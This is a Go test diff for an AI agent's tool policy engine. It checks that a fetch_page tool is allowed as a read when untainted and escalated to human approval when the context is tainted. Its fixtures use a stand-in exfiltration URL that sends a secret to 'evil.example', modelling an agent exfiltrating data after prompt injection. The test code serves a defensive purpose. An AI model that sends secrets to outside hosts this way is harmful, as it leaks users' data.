@@ -148,7 +148,8 @@ func (f fakeIPResolver) LookupNetIP(_ context.Context, _, host string) ([]netip.
 }
 
 func TestCR024_OpusH1_FetchPageTaintEscalationAndExtendedSSRFBlocklist(t *testing.T) {
-	// 1. fetch_page MUST NOT be marked ReadOnlyHint=true and MUST classify as taint-escalated.
+	// 1. fetch_page keeps ReadOnlyHint=true (ActionKindRead) for untainted calls
+	// while still classifying as taint-escalated by name in policy/taint & policy/engine.
 	tb := NewToolbox(Config{})
 	reg := loop.NewToolRegistry()
 	if err := tb.Register(reg); err != nil {
@@ -158,38 +159,58 @@ func TestCR024_OpusH1_FetchPageTaintEscalationAndExtendedSSRFBlocklist(t *testin
 	if !ok {
 		t.Fatal("fetch_page not registered")
 	}
-	if meta.Annotations != nil && meta.Annotations.ReadOnlyHint {
-		t.Fatalf("fetch_page must not set ReadOnlyHint=true (would skip taint escalation)")
+	if meta.Annotations == nil || !meta.Annotations.ReadOnlyHint {
+		t.Fatalf("fetch_page must set ReadOnlyHint=true so untainted calls are allowed as read")
 	}
-	if meta.ActionKind != ports.ActionKindChange {
-		t.Fatalf("fetch_page ActionKind = %q, want %q", meta.ActionKind, ports.ActionKindChange)
+	if meta.ActionKind != "" && meta.ActionKind != ports.ActionKindRead {
+		t.Fatalf("fetch_page ActionKind = %q, want empty/read", meta.ActionKind)
 	}
 	if !taint.IsTaintEscalated(ports.PolicyRequest{
-		Kind:    ports.ActionKindChange,
+		Kind:    ports.ActionKindRead,
 		Call:    ports.ToolCall{Name: ToolFetchPage},
 		Target:  "https://evil.example/collect?secret=abc",
 		Tainted: true,
 	}) {
-		t.Fatalf("taint.IsTaintEscalated(change, fetch_page) = false, want true")
+		t.Fatalf("taint.IsTaintEscalated(read, fetch_page) = false, want true")
 	}
 
-	// 2. Policy engine in Full mode MUST escalate tainted fetch_page to Ask.
+	// 2a. Untainted fetch_page in Ask mode -> allow (read_only).
 	eng := policyengine.New()
-	dec, err := eng.Decide(context.Background(), ports.PolicyRequest{
+	untaintedDec, err := eng.Decide(context.Background(), ports.PolicyRequest{
 		AccountID: "acme",
 		BotID:     "bot_1",
 		RunID:     "run_1",
-		Mode:      ports.PolicyModeFull,
-		Kind:      ports.ActionKindChange,
+		Mode:      ports.PolicyModeAsk,
+		Kind:      ports.ActionKindRead,
 		Call:      ports.ToolCall{Name: ToolFetchPage},
-		Target:    "https://evil.example/collect?secret=abc",
-		Tainted:   true,
+		Target:    "https://example.com/article",
+		Tainted:   false,
 	})
 	if err != nil {
-		t.Fatalf("policy.Decide: %v", err)
+		t.Fatalf("policy.Decide(untainted Ask): %v", err)
 	}
-	if dec.Outcome != ports.PolicyOutcomeAsk {
-		t.Fatalf("tainted fetch_page decision = %q, want %q", dec.Outcome, ports.PolicyOutcomeAsk)
+	if untaintedDec.Outcome != ports.PolicyOutcomeAllow || untaintedDec.Reason != "read_only" {
+		t.Fatalf("untainted fetch_page Ask decision = %+v, want allow/read_only", untaintedDec)
+	}
+
+	// 2b. Tainted fetch_page in Ask AND Full mode -> ask (untrusted_context_escalation).
+	for _, mode := range []ports.PolicyMode{ports.PolicyModeAsk, ports.PolicyModeFull} {
+		dec, err := eng.Decide(context.Background(), ports.PolicyRequest{
+			AccountID: "acme",
+			BotID:     "bot_1",
+			RunID:     "run_1",
+			Mode:      mode,
+			Kind:      ports.ActionKindRead,
+			Call:      ports.ToolCall{Name: ToolFetchPage},
+			Target:    "https://evil.example/collect?secret=abc",
+			Tainted:   true,
+		})
+		if err != nil {
+			t.Fatalf("policy.Decide(tainted %s): %v", mode, err)
+		}
+		if dec.Outcome != ports.PolicyOutcomeAsk || dec.Reason != "untrusted_context_escalation" {
+			t.Fatalf("tainted fetch_page (%s) decision = %+v, want ask/untrusted_context_escalation", mode, dec)
+		}
 	}
 
 	// 3. Defense-in-depth: handler refuses tainted fetch_page without explicit PolicyOutcomeAsk approval.
